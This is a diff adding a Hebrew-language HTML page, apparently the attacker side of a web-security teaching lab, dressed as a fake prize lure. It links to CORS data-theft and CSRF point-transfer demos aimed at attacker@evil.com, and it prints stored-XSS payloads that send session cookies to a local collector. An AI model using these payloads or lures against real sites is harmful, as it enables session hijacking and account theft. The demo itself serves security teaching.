@@ -1,0 +1,44 @@
+<!DOCTYPE html>
+<html lang="he" dir="rtl">
+<head>
+  <meta charset="UTF-8">
+  <title>🎁 מזל טוב! זכית</title>
+  <style>
+    body { font-family: system-ui, sans-serif; max-width: 760px; margin: 40px auto; padding: 0 20px; line-height: 1.7; color: #111; }
+    h1 { color: #b91c1c; }
+    .card { border: 1px solid #e5e7eb; border-radius: 12px; padding: 18px 22px; margin: 16px 0; background: #fafafa; }
+    code, pre { background: #111; color: #0f0; padding: 2px 6px; border-radius: 4px; direction: ltr; display: inline-block; }
+    pre { display: block; padding: 12px; overflow-x: auto; white-space: pre-wrap; word-break: break-all; }
+    a.btn { display: inline-block; background: #b91c1c; color: #fff; padding: 8px 16px; border-radius: 8px; text-decoration: none; margin-top: 8px; }
+    small { color: #666; }
+  </style>
+</head>
+<body>
+  <h1>🎁 מזל טוב! זכית בפרס</h1>
+  <p>לחצי על הקישורים כדי לקבל את הפרס שלך 😈 (זהו דף התוקף — סביבת הדגמה בלבד).</p>
+
+  <div class="card">
+    <h2>1. גניבת מידע דרך CORS</h2>
+    <p>קורא את הפרופיל הפרטי שלך מהאתר ושולח אותו לשרת התוקף.</p>
+    <a class="btn" href="cors.html">הפעלת התקיפה</a>
+  </div>
+
+  <div class="card">
+    <h2>2. העברת נקודות דרך CSRF</h2>
+    <p>מעביר נקודות מהחשבון שלך לחשבון התוקף, בלי שתאשרי.</p>
+    <a class="btn" href="csrf.html">תקיפה רגילה</a>
+    <a class="btn" href="/go/localhost:3000/csrf.html" style="background:#7c3aed">תקיפת עקיפה (לשלב ב')</a>
+    <br><small>התקיפה מעבירה נקודות אל <code>attacker@evil.com</code>. אפשר לשנות עם <code>?to=email</code>. יש לרשום חשבון תוקף כזה מראש כדי שיהיה למי לקבל.</small>
+  </div>
+
+  <div class="card">
+    <h2>3. גניבת סשן דרך Stored XSS</h2>
+    <p>הדביקי את ה-payload הבא כהמלצה חדשה באתר. כשמישהי תטען את הפיד, עוגיית הסשן שלה תישלח לשרת התוקף:</p>
+    <pre>&lt;img src=x onerror="new Image().src='http://localhost:4000/collect?label=xss-cookie&amp;data='+encodeURIComponent(document.cookie)"&gt;</pre>
+    <small>וקטור ה-<code>&lt;script&gt;</code> הקלאסי: </small>
+    <pre>&lt;script&gt;new Image().src='http://localhost:4000/collect?label=xss-cookie&amp;data='+encodeURIComponent(document.cookie)&lt;/script&gt;</pre>
+  </div>
+
+  <p><small>היומן של המידע הגנוב נשמר בקובץ <code>attacker/stolen.log</code> ומודפס גם למסוף.</small></p>
+</body>
+</html>
